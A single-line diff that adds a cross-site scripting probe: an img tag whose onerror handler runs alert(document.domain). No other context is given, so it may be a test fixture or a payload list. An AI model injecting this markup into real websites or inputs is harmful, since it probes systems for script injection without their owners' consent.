@@ -1,0 +1,1 @@
+<img src=ghostshell onerror=alert(document.domain)>
